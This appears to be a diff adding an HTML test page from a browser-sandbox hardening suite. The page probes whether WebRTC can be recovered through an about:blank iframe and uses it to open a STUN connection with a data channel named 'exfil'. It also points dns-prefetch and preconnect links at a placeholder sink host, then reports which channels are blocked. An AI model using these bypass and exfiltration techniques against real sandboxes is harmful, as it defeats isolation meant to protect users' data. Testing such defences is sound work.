@@ -1,0 +1,84 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>pending</title>
+  <link rel="dns-prefetch" href="__SINK_HTTP__">
+  <link rel="preconnect" href="__SINK_HTTP__">
+</head>
+<body>
+  <h1>Attack 05: WebRTC, Child-Frame Bypass, and DNS Prefetch Exfiltration</h1>
+  <pre id="result">running</pre>
+  <script>
+    (function () {
+      var directCtor = window.RTCPeerConnection || window.webkitRTCPeerConnection || window.mozRTCPeerConnection;
+
+      // Attempt child-frame bypass (ATTACK-step3-4.md #1): append an about:blank iframe and
+      // probe contentWindow, contentDocument.defaultView, and window.frames[0].
+      var frame = document.createElement("iframe");
+      document.body.appendChild(frame);
+      var contentWindowCtor = null;
+      var contentDocCtor = null;
+      var framesCtor = null;
+      try {
+        var cw = frame.contentWindow;
+        contentWindowCtor = cw && (cw.RTCPeerConnection || cw.webkitRTCPeerConnection);
+      } catch (_) {}
+      try {
+        var cd = frame.contentDocument;
+        var dv = cd && cd.defaultView;
+        contentDocCtor = dv && (dv.RTCPeerConnection || dv.webkitRTCPeerConnection);
+      } catch (_) {}
+      try {
+        var f0 = window.frames && window.frames[0];
+        framesCtor = f0 && (f0.RTCPeerConnection || f0.webkitRTCPeerConnection);
+      } catch (_) {}
+
+      var rtcCtor = directCtor || contentWindowCtor || contentDocCtor || framesCtor;
+      var summary = {
+        done: true,
+        direct: typeof directCtor === "function" ? "available" : "removed",
+        contentWindow: typeof contentWindowCtor === "function" ? "available" : "blocked",
+        contentDocument: typeof contentDocCtor === "function" ? "available" : "blocked",
+        frames: typeof framesCtor === "function" ? "available" : "blocked",
+        webrtc: "removed"
+      };
+
+      if (typeof rtcCtor !== "function") {
+        var report = JSON.stringify(summary);
+        document.getElementById("result").textContent = report;
+        document.title = report;
+        return;
+      }
+      try {
+        var pc = new rtcCtor({
+          iceServers: [{ urls: "stun:__SINK_STUN__" }]
+        });
+        pc.createDataChannel("exfil");
+        pc.createOffer()
+          .then(function (offer) { return pc.setLocalDescription(offer); })
+          .then(function () {
+            setTimeout(function () {
+              try { pc.close(); } catch (_) {}
+              summary.webrtc = "available";
+              var report = JSON.stringify(summary);
+              document.getElementById("result").textContent = report;
+              document.title = report;
+            }, 600);
+          })
+          .catch(function (e) {
+            summary.webrtc = "blocked:" + (e && e.name);
+            var report = JSON.stringify(summary);
+            document.getElementById("result").textContent = report;
+            document.title = report;
+          });
+      } catch (e) {
+        summary.webrtc = "threw:" + e.name;
+        var report = JSON.stringify(summary);
+        document.getElementById("result").textContent = report;
+        document.title = report;
+      }
+    })();
+  </script>
+</body>
+</html>
